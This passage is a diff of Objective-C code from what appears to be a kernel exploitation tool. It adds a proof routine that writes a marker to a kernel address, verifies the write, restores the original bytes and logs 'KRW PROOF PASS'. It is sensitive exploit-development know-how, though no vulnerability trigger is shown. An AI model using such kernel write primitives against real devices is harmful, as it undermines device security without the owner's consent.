+                                size:sizeof(observed) error:&writeError] &&
+            memcmp(observed, expected, sizeof(expected)) == 0;
+        NSError *restoreError = nil;
+        [self emit:[NSString stringWithFormat:
+            @"PROOF PHASE restore target=%@ size=0x%zx elapsed_ms=%llu",
+            Hex64(target), sizeof(marker), ElapsedMilliseconds(proofStart)]];
+        BOOL restoreIssued = [self publicWriteAtAddress:target input:baseline
+                                                   size:sizeof(marker)
+                                                  error:&restoreError];
+        BOOL restoreVerified = restoreIssued &&
+            [self publicReadAtAddress:envelopeAddress output:restored
+                                size:sizeof(restored) error:&restoreError] &&
+            memcmp(restored, baseline, sizeof(baseline)) == 0;
+        NSError *cleanupError = nil;
+        BOOL fixtureCleaned = [self zero64AtAddress:envelopeAddress
+                                              error:&cleanupError];
+        [self emit:[NSString stringWithFormat:
+            @"PROOF FIXTURE CLEANUP envelope=%@ zeroed=%d error=%@",
+            Hex64(envelopeAddress), fixtureCleaned,
+            cleanupError.localizedDescription ?: @"none"]];
+        if (!restoreVerified) {
+            return [self fail:[NSString stringWithFormat:
+                @"scratch restore failed: %@",
+                restoreError.localizedDescription ?: @"mismatch"]
+                         code:81 error:error];
+        }
+        if (!writeObserved) {
+            return [self fail:[NSString stringWithFormat:
+                @"scratch kwrite proof failed after exact restore: %@",
+                writeError.localizedDescription ?: @"mismatch"]
+                         code:82 error:error];
+        }
+        if (!fixtureCleaned) {
+            return [self fail:[NSString stringWithFormat:
+                @"scratch proof fixture cleanup failed: %@",
+                cleanupError.localizedDescription ?: @"unknown"]
+                         code:84 error:error];
+        }
+        [self emit:[NSString stringWithFormat:
+            @"KWRITE PASS %@ size=0x%zx aligned=1 neighbors=preserved restore=exact proof_mode=aligned-profile-gate elapsed_ms=%llu",
+            Hex64(target), sizeof(marker), ElapsedMilliseconds(proofStart)]];
+        [self emit:[NSString stringWithFormat:@"KRW PROOF PASS total_ms=%llu",
+            ElapsedMilliseconds(proofStart)]];
+        return YES;
+    }
+    if ((self.capabilities & requiredProofCapabilities) !=
+        requiredProofCapabilities) {
+        return [self fail:
+            @"write-capable profile does not advertise the full unaligned buffer proof capabilities"
+                     code:80 error:error];
+    }
     uint8_t baseline[24] = {0};
     uint8_t expected[24] = {0};
     uint8_t observed[24] = {0};
@@ -6390,7 +7227,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
 
     [self emit:[NSString stringWithFormat:
-        @"KWRITE PASS %@ size=0x%zx unaligned=1 cross_qword=1 neighbors=preserved restore=exact elapsed_ms=%llu",
+        @"KWRITE PASS %@ size=0x%zx unaligned=1 cross_qword=1 neighbors=preserved restore=exact proof_mode=unaligned-cross-qword elapsed_ms=%llu",
         Hex64(target), sizeof(marker), ElapsedMilliseconds(proofStart)]];
     [self emit:[NSString stringWithFormat:@"KRW PROOF PASS total_ms=%llu",
         ElapsedMilliseconds(proofStart)]];
